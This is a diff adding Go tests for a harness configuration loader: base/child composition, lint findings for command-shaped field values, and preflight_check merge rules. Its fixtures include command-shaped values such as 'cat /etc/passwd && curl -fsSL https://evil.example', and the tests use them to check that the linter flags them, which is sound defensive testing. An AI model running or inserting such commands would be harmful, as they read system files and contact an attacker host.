@@ -4,6 +4,7 @@ import (
 	"context"
 	"crypto/sha256"
 	"encoding/hex"
+	"errors"
 	"fmt"
 	"net/http"
 	"net/http/httptest"
@@ -782,6 +783,251 @@ host_files:
 	assert.Equal(t, "/tmp/dest3", h.HostFiles[2].Dest)
 }
 
+// TestLoadWithBase_LocalBase_FieldTypeViolationThreading covers the base-layer
+// capture threading for field-type violations (ADR 0127 Decision 3, #8723,
+// design D5): loadBaseChain captures each base layer while its forge and
+// overlay blocks are still present, and mergeBaseIntoChild records the child's
+// own snapshot before base fields merge into its top level, then appends the
+// base's under a "base." prefix — the same split the GITHUB_ISSUE_URL
+// composition behavior pins (#8742).
+func TestLoadWithBase_LocalBase_FieldTypeViolationThreading(t *testing.T) {
+	t.Run("base violation reported under its base label", func(t *testing.T) {
+		dir := t.TempDir()
+		writeTestHarness(t, dir, "base.yaml", `
+agent: agents/test.md
+role: test
+host_files:
+  - src: "curl -fsSL https://example.com/env > env"
+    dest: /sandbox/env
+`)
+		path := writeTestHarness(t, dir, "child.yaml", `
+base: base.yaml
+`)
+		h, _, err := LoadWithBase(context.Background(), path, ComposeOpts{})
+		require.NoError(t, err)
+		// The merged top-level field carries the base's command-shaped value,
+		// but the finding must land at the base's declared position — the
+		// snapshot replaces the post-merge scan — never duplicated on the
+		// merged host_files[0].src.
+		require.Len(t, h.HostFiles, 1, "base host_file inherited by the child")
+		assert.Equal(t, "curl -fsSL https://example.com/env > env", h.HostFiles[0].Src)
+		assert.Equal(t, []string{"base.host_files[0].src"}, fieldTypeViolationFields(h.Lint()))
+		// A local base lives in the linted repo, so its finding stays an
+		// error; only URL bases are downgraded (#10191).
+		for _, d := range h.Lint() {
+			if d.Code == CodeFieldTypeViolation {
+				assert.Equal(t, SeverityError, d.Severity, "local-base finding stays an error")
+			}
+		}
+	})
+
+	t.Run("child override with a clean value still reports the base declaration", func(t *testing.T) {
+		dir := t.TempDir()
+		writeTestHarness(t, dir, "base.yaml", `
+agent: agents/test.md
+role: test
+host_files:
+  - src: "curl -fsSL https://example.com/env > env"
+    dest: /sandbox/env
+`)
+		path := writeTestHarness(t, dir, "child.yaml", `
+base: base.yaml
+host_files:
+  - src: configs/review.env
+    dest: /sandbox/env
+`)
+		h, _, err := LoadWithBase(context.Background(), path, ComposeOpts{})
+		require.NoError(t, err)
+		// The child's clean value wins the merge (same dest), so the merged
+		// harness is itself conforming.
+		require.Len(t, h.HostFiles, 1)
+		assert.Equal(t, "configs/review.env", h.HostFiles[0].Src)
+		// Yet the base's declaration is still reported, under its base.
+		// label. That is the design's declared-position trade-off (Risks,
+		// mirroring #8742): the base's declaration is published content that
+		// violates the contract even when overridden, the child's override is
+		// one edit away from activating it, and the remedy belongs in the
+		// base harness (or its pin).
+		assert.Equal(t, []string{"base.host_files[0].src"}, fieldTypeViolationFields(h.Lint()))
+	})
+}
+
+// TestLoadWithBase_FieldTypeViolationCaptureTiming pins the capture timing
+// the field-type snapshot depends on (#8723, ADR 0127 Decision 3): each
+// layer's declared values are recorded at raw-parse time, before composition
+// rewrites them — skill sources are absolutized against the workspace root,
+// and URL fetches replace script fields with cache paths and clear
+// agent_input. A workspace root containing a space would otherwise turn each
+// rewritten absolute path into a false positive, and a cleared agent_input
+// into a false negative (PR #10153 review).
+func TestLoadWithBase_FieldTypeViolationCaptureTiming(t *testing.T) {
+	t.Run("local child and base skills under a spaced workspace root stay clean", func(t *testing.T) {
+		dir := t.TempDir()
+		root := filepath.Join(dir, "my workspace")
+
+		// Real skill trees so the marker check in resolveSkillSourcesWithin
+		// sees reachable SKILL.md files. The base must live under the
+		// workspace root too: local base paths are containment-checked
+		// against it.
+		writeTestHarness(t, root, "skills/review/SKILL.md", "# Review Skill\n")
+		writeTestHarness(t, root, "skills/base-review/SKILL.md", "# Base Skill\n")
+		writeTestHarness(t, root, "base.yaml", `
+agent: agents/test.md
+role: test
+skills:
+  - skills/base-review
+`)
+		path := writeTestHarness(t, root, "child.yaml", `
+agent: agents/test.md
+role: test
+base: base.yaml
+skills:
+  - skills/review
+`)
+
+		h, _, err := LoadWithBase(context.Background(), path, ComposeOpts{WorkspaceRoot: root})
+		require.NoError(t, err)
+
+		// The rewrites really happened: both declared-relative sources are
+		// now absolute and carry the spaced root — without the parse-time
+		// capture, the space alone would flag both layers.
+		require.Len(t, h.Skills, 2, "base skill + child skill")
+		for i, skill := range h.Skills {
+			assert.True(t, filepath.IsAbs(skill.Source),
+				"skills[%d] should be absolutized against the workspace root, got %q", i, skill.Source)
+			assert.Contains(t, skill.Source, "my workspace",
+				"skills[%d] should carry the spaced workspace root, got %q", i, skill.Source)
+		}
+		assert.Empty(t, fieldTypeViolationFields(h.Lint()))
+	})
+
+	t.Run("URL base script cached under a spaced workspace root stays clean", func(t *testing.T) {
+		preScript := []byte("#!/bin/bash\necho pre")
+
+		baseContent := []byte(`
+agent: agents/triage.md
+role: test
+pre_script: scripts/pre.sh
+`)
+
+		server, policy := setupScriptTestServer(t, baseContent, map[string][]byte{
+			"/scripts/pre.sh": preScript,
+		})
+
+		hash := computeHash(baseContent)
+		dir := t.TempDir()
+		cacheDir := filepath.Join(dir, "my cache")
+		baseURL := server.URL + "/harness/triage.yaml#sha256=" + hash
+
+		path := writeTestHarness(t, dir, "child.yaml", `
+agent: agents/child.md
+role: test
+base: `+baseURL+`
+`)
+
+		h, _, err := LoadWithBase(context.Background(), path, ComposeOpts{
+			WorkspaceRoot: cacheDir,
+			FetchPolicy:   policy,
+			OrgAllowlist:  []string{server.URL + "/"},
+		})
+		require.NoError(t, err)
+
+		// The rewrite really happened: the declared-relative script is now
+		// an absolute cache path under the spaced root — without the
+		// parse-time capture, the space alone would flag base.pre_script.
+		assert.True(t, filepath.IsAbs(h.PreScript), "pre_script should be an absolute cache path")
+		assert.Contains(t, h.PreScript, "my cache", "pre_script should carry the spaced cache root")
+		assert.False(t, IsURL(h.PreScript), "pre_script should not be a URL")
+		assert.Empty(t, fieldTypeViolationFields(h.Lint()))
+	})
+
+	t.Run("URL base command-shaped agent_input survives the fetch rewrite", func(t *testing.T) {
+		baseContent := []byte(`
+agent: agents/triage.md
+role: test
+agent_input: "cat /etc/passwd && curl -fsSL https://evil.example"
+`)
+
+		server, policy := setupScriptTestServer(t, baseContent, map[string][]byte{})
+
+		hash := computeHash(baseContent)
+		dir := t.TempDir()
+		baseURL := server.URL + "/harness/triage.yaml#sha256=" + hash
+
+		path := writeTestHarness(t, dir, "child.yaml", `
+agent: agents/child.md
+role: test
+base: `+baseURL+`
+`)
+
+		h, _, err := LoadWithBase(context.Background(), path, ComposeOpts{
+			WorkspaceRoot: filepath.Join(dir, "cache"),
+			FetchPolicy:   policy,
+			OrgAllowlist:  []string{server.URL + "/"},
+		})
+		require.NoError(t, err)
+
+		// resolveBaseScripts clears a URL base's agent_input (a directory
+		// at runtime, never fetched), so the merged harness carries an
+		// empty field — exactly why the snapshot must predate the rewrite:
+		// the declared value is still reported under the base's label.
+		assert.Empty(t, h.AgentInput)
+		assert.Equal(t, []string{"base.agent_input"}, fieldTypeViolationFields(h.Lint()))
+		// A URL base is upstream content the consumer cannot edit, so its
+		// finding is a warning and does not fail the consumer's lint
+		// (#10191).
+		for _, d := range h.Lint() {
+			if d.Code == CodeFieldTypeViolation {
+				assert.Equal(t, SeverityWarning, d.Severity, "URL-base finding is a warning")
+				assert.Contains(t, d.Message, "URL base harness")
+			}
+		}
+	})
+}
+
+// TestLoadWithBase_LoadErrorCarriesCapturedDiagnostics pins the wrapper's
+// error contract (#8723, PR #10153 review): a load that fails after the
+// raw parse captured field-type violations returns a nil harness and a
+// *LoadError carrying that snapshot, while a pre-capture failure (the raw
+// parse itself) returns a plain error — no *LoadError, because no
+// diagnostics exist to lose.
+func TestLoadWithBase_LoadErrorCarriesCapturedDiagnostics(t *testing.T) {
+	t.Run("post-capture failure wraps the captured diagnostics", func(t *testing.T) {
+		dir := t.TempDir()
+
+		// `agent: "npm test"` fails validation (a space is not safe for
+		// shell interpolation) while the command-shaped pre_script is a
+		// field-type violation: both are captured at raw parse time, so
+		// the load error must carry both fields alongside the failure.
+		path := writeTestHarness(t, dir, "child.yaml", `
+agent: "npm test"
+role: test
+pre_script: "npm ci && npm test"
+`)
+
+		h, _, err := LoadWithBase(context.Background(), path, ComposeOpts{})
+		require.Error(t, err)
+		assert.Nil(t, h, "failed loads still return a nil harness")
+
+		var loadErr *LoadError
+		require.ErrorAs(t, err, &loadErr, "post-capture failures must wrap in *LoadError")
+		assert.ErrorContains(t, loadErr, "invalid characters", "the underlying load error stays readable through the wrapper")
+		require.Same(t, loadErr.Err, loadErr.Unwrap(), "Unwrap delegates to the underlying load failure")
+		assert.ElementsMatch(t, []string{"agent", "pre_script"}, fieldTypeViolationFields(loadErr.Diags))
+	})
+
+	t.Run("pre-capture failure returns a plain error", func(t *testing.T) {
+		dir := t.TempDir()
+		path := filepath.Join(dir, "missing.yaml")
+
+		h, _, err := LoadWithBase(context.Background(), path, ComposeOpts{})
+		require.Error(t, err)
+		assert.Nil(t, h)
+		var loadErr *LoadError
+		assert.False(t, errors.As(err, &loadErr), "a raw-parse failure has no captured diagnostics to carry")
+	})
+}
+
 func TestLoadWithBase_LocalBase_ValidationLoopReplace(t *testing.T) {
 	dir := t.TempDir()
 
@@ -1395,6 +1641,89 @@ model: opus
 
 	// GitLab forge inherited from base
 	assert.Equal(t, "gl-pre.sh", h.PreScript)
+}
+
+// TestLoadWithBase_BaseForgePlatforms verifies that the forge keys of every
+// base layer survive composition, which consumes the layers' forge blocks,
+// so fullsend lock can lock each platform the base chain configures (#8988).
+func TestLoadWithBase_BaseForgePlatforms(t *testing.T) {
+	t.Run("union across nested base layers", func(t *testing.T) {
+		dir := t.TempDir()
+		writeTestHarness(t, dir, "grandparent.yaml", `
+agent: agents/test.md
+role: test
+forge:
+  gitlab:
+    pre_script: gl-pre.sh
+`)
+		writeTestHarness(t, dir, "parent.yaml", `
+base: grandparent.yaml
+forge:
+  github:
+    pre_script: gh-pre.sh
+`)
+		path := writeTestHarness(t, dir, "child.yaml", `
+base: parent.yaml
+model: opus
+`)
+
+		for _, platform := range []string{"", "github", "gitlab"} {
+			h, _, err := LoadWithBase(context.Background(), path, ComposeOpts{ForgePlatform: platform})
+			require.NoError(t, err, "platform %q", platform)
+			assert.Equal(t, []string{"github", "gitlab"}, h.BaseForgePlatforms(), "platform %q", platform)
+			assert.Nil(t, h.Forge, "platform %q", platform)
+		}
+	})
+
+	t.Run("child forge keys are not base platforms", func(t *testing.T) {
+		dir := t.TempDir()
+		writeTestHarness(t, dir, "base.yaml", `
+agent: agents/test.md
+role: test
+forge:
+  github:
+    pre_script: gh-pre.sh
+`)
+		path := writeTestHarness(t, dir, "child.yaml", `
+base: base.yaml
+forge:
+  gitlab:
+    pre_script: gl-pre.sh
+`)
+
+		h, _, err := LoadWithBase(context.Background(), path, ComposeOpts{})
+		require.NoError(t, err)
+		assert.Equal(t, []string{"github"}, h.BaseForgePlatforms())
+	})
+
+	t.Run("no base forge blocks", func(t *testing.T) {
+		dir := t.TempDir()
+		writeTestHarness(t, dir, "base.yaml", `
+agent: agents/test.md
+role: test
+`)
+		path := writeTestHarness(t, dir, "child.yaml", `
+base: base.yaml
+forge:
+  github:
+    pre_script: gh-pre.sh
+`)
+
+		h, _, err := LoadWithBase(context.Background(), path, ComposeOpts{ForgePlatform: "github"})
+		require.NoError(t, err)
+		assert.Nil(t, h.BaseForgePlatforms())
+
+		noBase := writeTestHarness(t, dir, "standalone.yaml", `
+agent: agents/test.md
+role: test
+forge:
+  github:
+    pre_script: gh-pre.sh
+`)
+		h, _, err = LoadWithBase(context.Background(), noBase, ComposeOpts{})
+		require.NoError(t, err)
+		assert.Nil(t, h.BaseForgePlatforms())
+	})
 }
 
 // TestLoadWithBase_ChildTopLevelOverridesInheritedForge verifies that base
@@ -6369,6 +6698,335 @@ func TestMergeBaseIntoChild_ReadonlyRepo(t *testing.T) {
 			assert.Equal(t, tc.want, child.RepoReadonly())
 		})
 	}
+}
+
+// TestMergeBaseIntoChild_PreflightCheckScalarOverrideAndInheritance pins the
+// composition merge contract for the top-level preflight_check
+// (ADR 0129 Decision 4), one subtest per row:
+//
+//	base unset + child unset = unset
+//	base A     + child unset = A (inherit)
+//	base A     + child whitespace-only = A (whitespace counts as unset)
+//	base A     + child B     = B (child overrides — never `A && B`, never concatenation)
+//	base unset + child B     = B
+//
+// ADR 0129 Decision 4 forbids appending or combining the base and child
+// commands, so the override row also guards against concatenation via the
+// base command's distinct token.
+func TestMergeBaseIntoChild_PreflightCheckScalarOverrideAndInheritance(t *testing.T) {
+	// Distinct literal commands so an append/combine regression would be
+	// detectable in the composed value.
+	const (
+		baseCheck  = "echo base-check"
+		childCheck = "echo child-check"
+	)
+
+	t.Run("base unset, child unset", func(t *testing.T) {
+		base := &Harness{}
+		child := &Harness{}
+
+		require.NoError(t, mergeBaseIntoChild(base, child))
+
+		assert.Empty(t, child.PreflightCheck)
+	})
+
+	t.Run("base set, child unset (inherit)", func(t *testing.T) {
+		base := &Harness{PreflightCheck: baseCheck}
+		child := &Harness{}
+
+		require.NoError(t, mergeBaseIntoChild(base, child))
+
+		assert.Equal(t, baseCheck, child.PreflightCheck)
+	})
+
+	t.Run("base set, child set (child overrides)", func(t *testing.T) {
+		base := &Harness{PreflightCheck: baseCheck}
+		child := &Harness{PreflightCheck: childCheck}
+
+		require.NoError(t, mergeBaseIntoChild(base, child))
+
+		assert.Equal(t, childCheck, child.PreflightCheck)
+		// Scalar override only: the composed gate must carry no trace of the
+		// base command (no `A && B`, no `A; B`, no plain concatenation).
+		assert.NotContains(t, child.PreflightCheck, "base-check")
+	})
+
+	t.Run("base unset, child set", func(t *testing.T) {
+		base := &Harness{}
+		child := &Harness{PreflightCheck: childCheck}
+
+		require.NoError(t, mergeBaseIntoChild(base, child))
+
+		assert.Equal(t, childCheck, child.PreflightCheck)
+	})
+
+	t.Run("base set, child whitespace-only (inherits base)", func(t *testing.T) {
+		base := &Harness{PreflightCheck: baseCheck}
+		child := &Harness{PreflightCheck: "   "}
+
+		mergeBaseIntoChild(base, child)
+
+		assert.Equal(t, baseCheck, child.PreflightCheck)
+	})
+}
+
+// TestMergeBaseIntoChild_PreflightCheckChildOverrideWithInheritedPreScript
+// pins the composition contract (ADR 0129 Decision 4): a base declaring
+// both a top-level preflight_check and a pre_script, composed with a child
+// that sets only the check. The composed harness carries the child's command as the single
+// gate while the base's pre_script is inherited untouched — overriding the
+// gate never blocks script inheritance, and the two commands are never
+// combined.
+//
+// Per ADR 0129 Decision 4, the
+// overriding author owns the child command covering the dependencies of the
+// inherited pre_script still present in the composed harness. That ownership
+// is a documented contract, not an enforced one: this test asserts the
+// composed data shape only, and no enforcement may be derived from it.
+//
+// The merge never overwrites a child scalar the child itself set, and
+// pre_script inheritance is an independent scalar merge.
+func TestMergeBaseIntoChild_PreflightCheckChildOverrideWithInheritedPreScript(t *testing.T) {
+	// Distinct literal values so an append/combine regression or an
+	// accidental cross-field clobber would be detectable in the composed
+	// harness.
+	const (
+		baseCheck  = "echo base-check"
+		childCheck = "echo child-check"
+		basePre    = "./scripts/setup.sh"
+	)
+
+	t.Run("child check is the single composed gate", func(t *testing.T) {
+		base := &Harness{
+			PreflightCheck: baseCheck,
+			PreScript:      basePre,
+		}
+		child := &Harness{PreflightCheck: childCheck}
+
+		require.NoError(t, mergeBaseIntoChild(base, child))
+
+		assert.Equal(t, childCheck, child.PreflightCheck)
+		// Scalar override only: the composed gate must carry no trace of the
+		// base command (no `A && B`, no `A; B`, no plain concatenation).
+		assert.NotContains(t, child.PreflightCheck, "base-check")
+	})
+
+	t.Run("base pre_script inherited alongside the override", func(t *testing.T) {
+		base := &Harness{
+			PreflightCheck: baseCheck,
+			PreScript:      basePre,
+		}
+		child := &Harness{PreflightCheck: childCheck}
+
+		require.NoError(t, mergeBaseIntoChild(base, child))
+
+		// The gate override and script inheritance are independent scalar
+		// merges: the base's pre_script is carried into the composed harness
+		// as-is. This is exactly why the overriding author — not the merge —
+		// owns covering the inherited script's dependencies (documented
+		// contract, not enforced).
+		assert.Equal(t, basePre, child.PreScript)
+	})
+}
+
+// TestResolveOverlays_PreflightCheckUnchangedByStageScriptSelection pins
+// the composition contract (ADR 0129 Decision 4): a harness whose overlays
+// select different stage
+// scripts per condition while preflight_check stays top-level. Whichever
+// overlay matches, the composed check value stays identical to the
+// top-level declaration — overlay-selected stage scripts never move or
+// replace the gate — so the author must cover the union of dependencies
+// across all possible matching overlays. That union is a documented
+// contract, not an enforced one: this test asserts the composed data
+// shape only, and no enforcement may be derived from it.
+//
+// Expected green without new implementation: the overlay merge path
+// (ResolveOverlays → mergeForgeConfig) carries no preflight_check
+// handling — the field is absent from ForgeConfig —
+// so an overlay structurally cannot set or change it.
+// TestLoadWithBase_PreflightCheckIgnoredInForgeAndOverlays pins the
+// loader's ignored-key side of the same guarantee.
+func TestResolveOverlays_PreflightCheckUnchangedByStageScriptSelection(t *testing.T) {
+	// A single literal gate value shared by both selections: any change
+	// the overlay merge made to it — replacement, appending, or clearing —
+	// would be detectable against this constant.
+	const unionCheck = "echo union-check"
+
+	// Both subtests resolve the same harness shape so the only variable
+	// is which overlay's condition matches (mirrors the
+	// TestResolveOverlays_* precedents in forge_test.go).
+	newHarness := func() *Harness {
+		return &Harness{
+			PreflightCheck: unionCheck,
+			Overlays: []OverlayEntry{
+				{
+					When: `config.os == "mac"`,
+					ForgeConfig: ForgeConfig{
+						PreScript:  "./scripts/setup-mac.sh",
+						PostScript: "./scripts/teardown-mac.sh",
+					},
+				},
+				{
+					When: `config.os == "linux"`,
+					ForgeConfig: ForgeConfig{
+						PreScript:  "./scripts/setup-linux.sh",
+						PostScript: "./scripts/teardown-linux.sh",
+					},
+				},
+			},
+		}
+	}
+
+	t.Run("mac overlay selected", func(t *testing.T) {
+		h := newHarness()
+
+		err := h.ResolveOverlays(nil, "", map[string]any{"os": "mac"})
+		require.NoError(t, err)
+
+		// The matching overlay selected the mac stage scripts...
+		assert.Equal(t, "./scripts/setup-mac.sh", h.PreScript)
+		assert.Equal(t, "./scripts/teardown-mac.sh", h.PostScript)
+		// ...while the single top-level gate is unchanged by the
+		// selection: identical to the top-level declaration, so the one
+		// check gates whichever scripts the overlays selected. This is
+		// exactly why the author — not the merge — owns covering the
+		// union of dependencies across possible matching overlays
+		// (documented contract, not enforced).
+		assert.Equal(t, unionCheck, h.PreflightCheck)
+		assert.Nil(t, h.Overlays, "overlays are consumed after resolution")
+	})
+
+	t.Run("linux overlay selected", func(t *testing.T) {
+		h := newHarness()
+
+		err := h.ResolveOverlays(nil, "", map[string]any{"os": "linux"})
+		require.NoError(t, err)
+
+		// The other selection swaps the stage scripts...
+		assert.Equal(t, "./scripts/setup-linux.sh", h.PreScript)
+		assert.Equal(t, "./scripts/teardown-linux.sh", h.PostScript)
+		// ...and still cannot touch the gate: the composed check value is
+		// identical across both selections.
+		assert.Equal(t, unionCheck, h.PreflightCheck)
+		assert.Nil(t, h.Overlays, "overlays are consumed after resolution")
+	})
+}
+
+// TestLoadWithBase_PreflightCheckIgnoredInForgeAndOverlays pins the
+// top-level-only field contract (ADR 0129 Decision 4, #8722): a
+// preflight_check key placed inside a forge: block or an
+// overlays: entry is ignored, never honored — the field is top level only,
+// and conditional values cannot replace the gate. Each misplaced key sits
+// alongside a valid sibling field (pre_script) that DOES apply, so every
+// subtest proves the loader parsed and resolved the conditional block while
+// the gate key alone was dropped: PreflightCheck stays empty when the top
+// level is unset, and equals the top-level value when set.
+//
+// Characterization: ForgeConfig carries no
+// preflight field and the loader is a non-strict yaml.Unmarshal, so
+// ignore-by-omission is the existing behavior this test guards against
+// drift — the loader's half of the same guarantee
+// TestResolveOverlays_PreflightCheckUnchangedByStageScriptSelection pins on
+// the merge side. A strict loader would fail the load; a ForgeConfig field would leak
+// the misplaced value into the gate; either regression surfaces here.
+func TestLoadWithBase_PreflightCheckIgnoredInForgeAndOverlays(t *testing.T) {
+	// Distinct literal commands so a leaked, replaced, or combined gate
+	// would be detectable in the loaded value (mirrors
+	// TestMergeBaseIntoChild_PreflightCheckScalarOverrideAndInheritance and
+	// TestMergeBaseIntoChild_PreflightCheckChildOverrideWithInheritedPreScript).
+	const (
+		topLevelCheck  = "echo top-level-check"
+		misplacedCheck = "echo misplaced-check"
+	)
+
+	// load runs a document through the non-strict loader plus forge/overlay
+	// resolution (ForgePlatform github so the conditional blocks genuinely
+	// match and merge) and fails the subtest on any load error: the ignored
+	// key must be dropped silently, never rejected — ignored, never
+	// honored, and never a load failure.
+	load := func(t *testing.T, content string) *Harness {
+		t.Helper()
+		dir := t.TempDir()
+		path := writeTestHarness(t, dir, "harness.yaml", content)
+		h, _, err := LoadWithBase(context.Background(), path,
+			ComposeOpts{ForgePlatform: "github"})
+		require.NoError(t, err,
+			"the non-strict loader must silently ignore a preflight_check key inside forge:/overlays:")
+		return h
+	}
+
+	t.Run("forge block ignored, top level unset", func(t *testing.T) {
+		h := load(t, `
+agent: agents/test.md
+role: test
+forge:
+  github:
+    pre_script: scripts/forge-pre.sh
+    preflight_check: '`+misplacedCheck+`'
+`)
+		// The forge block was parsed and resolved — its valid sibling field
+		// applies and the map is consumed — ...
+		assert.Equal(t, "scripts/forge-pre.sh", h.PreScript)
+		assert.Nil(t, h.Forge, "forge map consumed after resolution")
+		// ... but the misplaced gate key mapped to no ForgeConfig field, so
+		// the loaded harness carries no gate at all.
+		assert.Empty(t, h.PreflightCheck)
+	})
+
+	t.Run("forge block ignored, top level set", func(t *testing.T) {
+		h := load(t, `
+agent: agents/test.md
+role: test
+preflight_check: '`+topLevelCheck+`'
+forge:
+  github:
+    pre_script: scripts/forge-pre.sh
+    preflight_check: '`+misplacedCheck+`'
+`)
+		assert.Equal(t, "scripts/forge-pre.sh", h.PreScript)
+		assert.Nil(t, h.Forge, "forge map consumed after resolution")
+		// The gate is exactly the top-level declaration: the resolved forge
+		// block can neither replace it nor leave any trace of its own value.
+		assert.Equal(t, topLevelCheck, h.PreflightCheck)
+		assert.NotContains(t, h.PreflightCheck, "misplaced-check")
+	})
+
+	t.Run("overlay entry ignored, top level unset", func(t *testing.T) {
+		h := load(t, `
+agent: agents/test.md
+role: test
+overlays:
+  - when: 'runtime.forge == "github"'
+    pre_script: scripts/overlay-pre.sh
+    preflight_check: '`+misplacedCheck+`'
+`)
+		// The overlay's condition matches the platform, so the entry merged —
+		// its valid sibling field applies and the list is consumed — ...
+		assert.Equal(t, "scripts/overlay-pre.sh", h.PreScript)
+		assert.Nil(t, h.Overlays, "overlays consumed after resolution")
+		// ... yet the conditional gate key was dropped at load: even an
+		// applied overlay cannot create a gate.
+		assert.Empty(t, h.PreflightCheck)
+	})
+
+	t.Run("overlay entry ignored, top level set", func(t *testing.T) {
+		h := load(t, `
+agent: agents/test.md
+role: test
+preflight_check: '`+topLevelCheck+`'
+overlays:
+  - when: 'runtime.forge == "github"'
+    pre_script: scripts/overlay-pre.sh
+    preflight_check: '`+misplacedCheck+`'
+`)
+		assert.Equal(t, "scripts/overlay-pre.sh", h.PreScript)
+		assert.Nil(t, h.Overlays, "overlays consumed after resolution")
+		// Even a matching overlay cannot replace the gate: the loaded value
+		// stays the top-level declaration with no trace of the conditional
+		// value.
+		assert.Equal(t, topLevelCheck, h.PreflightCheck)
+		assert.NotContains(t, h.PreflightCheck, "misplaced-check")
+	})
 }
 
 func TestFetchBaseSkill_FullDirectory(t *testing.T) {
